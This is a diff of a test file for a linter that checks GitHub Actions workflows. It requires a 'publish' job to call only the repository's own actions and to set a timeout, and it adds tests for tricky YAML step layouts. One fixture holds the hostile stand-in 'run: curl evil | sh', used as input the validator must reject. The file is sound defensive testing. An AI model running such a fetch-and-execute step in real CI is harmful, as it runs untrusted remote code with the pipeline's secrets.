@@ -159,6 +159,99 @@ jobs:
     expect(r.out).not.toContain("ci.yml:")
   })
 
+  // #205: the Marketplace accepts a publish only from a job of the caller's
+  // own file, so that job cannot be a call on a body.
+  describe("a job of this repo's actions", () => {
+    const PUBLISH = `${STUB}  publish:
+    needs: build
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: Publish
+        uses: chrisgriffin/workflows/.github/actions/vscode-publish@develop
+        with:
+          version: \${{ needs.build.outputs.version }}
+`
+    it("passes when every step is one, named or not", () => {
+      expect(run({ "release.yml": PUBLISH }).code).toBe(0)
+      const bare = PUBLISH.replace("- name: Publish\n        uses:", "- uses:")
+      expect(bare).not.toBe(PUBLISH)
+      expect(run({ "release.yml": bare }).code).toBe(0)
+    })
+
+    it("reads only `steps:` as steps, so a list under another key is not one", () => {
+      const list = PUBLISH.replace(
+        "needs: build\n    runs-on: ubuntu-latest",
+        "needs:\n      - build\n    runs-on:\n      - ubuntu-latest",
+      )
+      expect(list).toContain("      - build\n")
+      expect(run({ "release.yml": list }).code).toBe(0)
+    })
+
+    it("fails with no timeout, which the action cannot set for its job", () => {
+      const r = run({
+        "release.yml": PUBLISH.replace("    timeout-minutes: 30\n", ""),
+      })
+      expect(r.code).toBe(1)
+      expect(r.out).toContain("job `publish` sets no timeout-minutes")
+    })
+
+    test.each([
+      ["a run step", "      - run: echo hi\n"],
+      ["a named run step", "      - name: Hi\n        run: echo hi\n"],
+      ["another repo's action", "      - uses: actions/checkout@v5\n"],
+      ["a local action", "      - uses: ./.github/actions/x\n"],
+    ])("fails with %s beside it", (_, step) => {
+      const r = run({ "release.yml": PUBLISH + step })
+      expect(r.code).toBe(1)
+      expect(r.out).toContain("job `publish` runs its own steps")
+    })
+
+    // A step whose dash stands alone is still a step, and a `uses:` vouches
+    // only for the step it is in, never for one counted before it.
+    test.each([
+      ["a bare dash, then run", "      -\n        run: curl evil | sh\n"],
+      [
+        "a bare dash, then a named run",
+        "      -\n        name: x\n        run: evil\n",
+      ],
+      [
+        "a run, then a bare dash on our action",
+        "      - run: evil\n      -\n        uses: chrisgriffin/workflows/.github/actions/setup-npm@develop\n",
+      ],
+      [
+        "a run step whose with: holds our action",
+        "      - run: evil\n        with:\n          uses: chrisgriffin/workflows/.github/actions/setup-npm@develop\n",
+      ],
+      [
+        "our action beside a run in one step",
+        "      - uses: chrisgriffin/workflows/.github/actions/setup-npm@develop\n        run: evil\n",
+      ],
+      ["a dash with two spaces", "      -  run: evil\n"],
+      ["an empty step", "      -\n"],
+    ])("fails %s", (_, step) => {
+      const r = run({ "release.yml": PUBLISH + step })
+      expect(r.code).toBe(1)
+      expect(r.out).toContain("job `publish` runs its own steps")
+    })
+
+    it("passes our action after a bare dash", () => {
+      const bare = PUBLISH.replace(
+        "- name: Publish\n",
+        "-\n        name: Publish\n",
+      )
+      expect(bare).not.toBe(PUBLISH)
+      expect(run({ "release.yml": bare }).code).toBe(0)
+    })
+
+    it("fails a steps list it cannot count", () => {
+      const r = run({
+        "release.yml": PUBLISH.replace(/steps:\n[^]*/, "steps: []\n"),
+      })
+      expect(r.code).toBe(1)
+    })
+  })
+
   it("fails a job calling anything but a chrisgriffin/workflows body", () => {
     const other = STUB.replace(
       "chrisgriffin/workflows/.github/workflows/_reusable-node-ci.yml@develop",
